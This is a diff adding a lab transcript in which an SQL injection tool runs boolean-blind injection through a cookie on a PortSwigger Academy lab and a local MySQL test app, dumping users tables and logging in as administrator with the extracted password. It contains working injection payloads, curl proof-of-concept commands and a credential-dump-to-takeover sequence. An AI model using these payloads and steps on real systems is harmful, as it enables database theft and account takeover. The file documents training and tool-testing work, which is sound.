@@ -1,0 +1,105 @@
+# LAB-25 transcript — PortSwigger Academy "Blind SQL injection with conditional
+# responses". The injection point is the TrackingId analytics cookie; the query
+# results are never returned and errors are suppressed. The only oracle is the
+# presence or absence of the string "Welcome back" in the page.
+#
+# All three runs are the same build. RUN 2 retrieved the administrator's
+# password; the instance read "Not solved" before it and was solved by the login
+# that followed. No code changed for this lab.
+
+# ---------------------------------------------------------------------------
+# RUN 1 — cold. Cookie injection, boolean-blind, with the oracle pinned by
+# --string. Note the detected case is "Page Content": the true and false pages
+# are the same size to within a few bytes, so the phrase is the whole signal.
+$ sqlex -u https://0a590007032620a6822c15ac0051005f.web-security-academy.net/ --cookie 'TrackingId=HmvUojwZc6Khv7Mk' -t B -b --flush-session --threads 8 --string 'Welcome back' --banner --current-user --current-db
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 08843=8843-- wXyW
+  Evidence : true/false pair differentiated by Page Content; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId=HmvUojwZc6Khv7Mk'\'' AND 08843=8843-- wXyW' 'https://0a590007032620a6822c15ac0051005f.web-security-academy.net/'
+
+[INFO] banner: 'PostgreSQL 12.22 (Ubuntu 12.22-0ubuntu0.20.04.4) on x86_64-pc-linux-gnu, compiled by gcc (Ubuntu 9.4.0-1ubuntu1~20.04.2) 9.4.0, 64-bit'
+[INFO] current user: 'peter'
+[INFO] current database: 'public'
+
+[STATS] 1036 requests in 122.6s
+
+# ---------------------------------------------------------------------------
+# RUN 2 — the credential dump, warm session. Three rows, two columns, one bit
+# per request. This is what a blind lab costs when there is no UNION to use.
+$ sqlex -u https://0a590007032620a6822c15ac0051005f.web-security-academy.net/ --cookie 'TrackingId=HmvUojwZc6Khv7Mk' -b --threads 8 --string 'Welcome back' -D public -T users -C 'username,password' --count --dump
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 08843=8843-- wXyW
+  Evidence : true/false pair differentiated by Page Content; 5 independent arithmetic conditions reproduced the split
+  Source   : replayed from session file (no re-detection)
+
+[POC] curl -sS -k -i -H 'Cookie: TrackingId=HmvUojwZc6Khv7Mk'\'' AND 08843=8843-- wXyW' 'https://0a590007032620a6822c15ac0051005f.web-security-academy.net/'
+
+[INFO] table 'public.users' has 3 entries
+
+[INFO] dumping table 'public.users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| administrator | ayetzj7w8belm5v7b8mc |
+| carlos        | zx04607ug5f3dml1z89r |
+| wiener        | f8e7a8v9u2macj5kzg2w |
++---------------+----------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 669 requests in 113.1s
+
+# ---------------------------------------------------------------------------
+# Solving the lab: log in as administrator with the extracted password.
+$ CSRF=$(curl -s -c c.txt "$B/login" | grep -oP 'name="csrf" value="\K[^"]+')
+$ curl -s -b c.txt -c c.txt -d "csrf=$CSRF&username=administrator&password=ayetzj7w8belm5v7b8mc" "$B/login" -o /dev/null -w '%{http_code}\n'
+302
+$ curl -s -b c.txt "$B/my-account" | grep -o 'Your username is: administrator'
+Your username is: administrator
+$ curl -s "$B/" | grep -oE 'is-solved|Congratulations[^<]*'
+Congratulations, you solved the lab!
+is-solved
+
+# ---------------------------------------------------------------------------
+# RUN 3 — the local MySQL cookie lab, same shape (cookie parameter, string
+# oracle, blind dump of a users table) against a database this repository
+# controls. The four rows are the ones LAB-01 extracted through a GET
+# parameter, so the cookie path and the query-string path agree.
+$ sqlex -u http://127.0.0.1:8000/mysql/prefs --cookie 'pid=1' -t B -b --flush-session --threads 8 --string 'Gaming Mouse' -D shop -T users -C 'username,password' --count --dump
+
+[INFO] testing 'COOKIE' parameter 'pid'
+[SUCCESS] 'pid' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 03301=3301
+  Evidence : true/false pair differentiated by Page Content; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i -H 'Cookie: pid=1 AND 03301=3301' 'http://127.0.0.1:8000/mysql/prefs'
+
+[INFO] table 'shop.users' has 4 entries
+
+[INFO] dumping table 'shop.users' (4 rows)
+
++---------------+-------------------+
+| username      | password          |
++---------------+-------------------+
+| administrator | s3cr3t_adm1n_p4ss |
+| carlos        | montoya           |
+| nullneun      | g0ph3r_r0cks      |
+| wiener        | peter             |
++---------------+-------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 624 requests in 3.3s
